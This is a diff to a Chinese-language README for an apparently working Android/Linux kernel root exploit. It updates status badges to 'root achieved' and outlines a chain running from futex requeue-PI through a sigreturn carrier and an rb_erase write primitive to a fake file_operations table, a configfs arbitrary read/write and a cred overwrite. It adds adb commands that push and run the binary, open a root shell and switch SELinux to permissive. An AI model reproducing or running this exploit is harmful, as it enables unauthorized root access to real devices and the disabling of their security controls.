@@ -16,16 +16,35 @@
 <br/>
 
 ![leak](https://img.shields.io/badge/KASLR%20leak-✅%20verified-3DDC84)
-![carrier](https://img.shields.io/badge/sendmsg%20carrier-✅%20no%20panic-3DDC84)
-![write](https://img.shields.io/badge/write%20primitive-🚧%20blocked-FBBC04)
-![root](https://img.shields.io/badge/root-❌%20not%20achieved-EA4335)
+![write](https://img.shields.io/badge/write%20primitive-✅%20rb__erase-3DDC84)
+![root](https://img.shields.io/badge/root-✅%20achieved%20(uid%3D0)-3DDC84)
 
 </div>
 
 ---
 
+> [!NOTE]
+> **状态更新（2026-12-29）：已打通，真机拿到 `uid=0` root。**
+>
+> 新链条见 **[docs/11-lsp-chain.md](docs/11-lsp-chain.md)**（代码 `exploit/src/core/lsp.c`，入口 `--lsp`，
+> 二进制 `bin/lsp_gl_arm64`）：
+>
+> ```
+> FUTEX_CMP_REQUEUE_PI -EDEADLK → 悬空 pi_blocked_on
+>   → B 线程 sys_rt_sigreturn 把 0x200B vregs 拷到内核栈 T-0x280（盖住 rt_waiter @ T-0x190）
+>   → sched_setattr(B) → rt_mutex_adjust_prio_chain [7] rt_mutex_dequeue → rb_erase
+>   → *(ashmem_misc.fops) = holder select 栈上的 fake file_operations 表
+>   → configfs 任意读写 → 改 cred → uid=0
+> ```
+>
+> 该链**不依赖 KernelSnitch / 不需要内核页**，用 sigreturn 载体一次性解决「载体够不到
+> waiter」与「[550] 需要 fake_task」两个卡点（详见文档 §1、§4）。
+> 仍待完成：SELinux 域仍为 `u:r:shell:s0`、root 为单进程凭据级（重启恢复）、持久化/su 未做。
+
+---
+
 > [!WARNING]
-> **当前状态：未打通。**
+> **以下为 2026-12-14 的旧链状态（保留作历史记录）。**
 > KASLR 泄漏、符号表、栈几何、`sendmsg` 栈载体**全部验证可用**。
 > 页获取障碍已解决：KernelSnitch 从「命中率 2.3%」修到「命中率 99%」实测数据：「3/3 成功、`attempt=1`」，
 > 见 [docs/05-kernelsnitch-fix.md](docs/05-kernelsnitch-fix.md)。
@@ -78,6 +97,33 @@
 ---
 
 ## 🚀 完整利用：怎么跑
+
+### ✅ 新链（已打通，推荐）
+
+```bash
+adb push bin/lsp_gl_arm64 /data/local/tmp/lsp_gl
+adb shell chmod 755 /data/local/tmp/lsp_gl
+
+# 完整链路：uid=0 后退出
+adb shell 'cd /data/local/tmp && ./lsp_gl --lsp'
+
+# root 后直接给 root shell
+adb shell 'cd /data/local/tmp && printf "id\ngetenforce\nexit\n" | LSP_EXEC_SHELL=1 ./lsp_gl --lsp'
+
+# 关 SELinux（仅内存态，重启恢复）
+adb shell 'cd /data/local/tmp && LSPRIV_PERMISSIVE=1 ./lsp_gl --lsp'
+```
+
+| 文件 | 内容 |
+|---|---|
+| **`bin/lsp_gl_arm64`** | 新链编译产物（160 KB），真机验证通过 |
+| `exploit/src/core/lsp.c` | 新链全部逻辑（holder / sigreturn 载体 / 三角 futex / 写原语 / fops 窗口 / root） |
+| **`docs/11-lsp-chain.md`** | 新链完整技术文档：偏移、payload 布局、写形状、**调试方法与踩坑清单** |
+
+环境变量：`LSP_HOLDER_ONLY=1`（只测 holder）、`LSP_SPIN_TEST=1` / `LSP_CRASH_TEST=1`（载体探针）、
+`LSP_EXEC_SHELL=1`、`LSPRIV_PERMISSIVE=1`、`LSPRIV_TARGET_PID=<pid>`。
+
+### 🕰 旧链（2026-12-14，保留作记录，未打通第 12 环）
 
 ### 文件
 
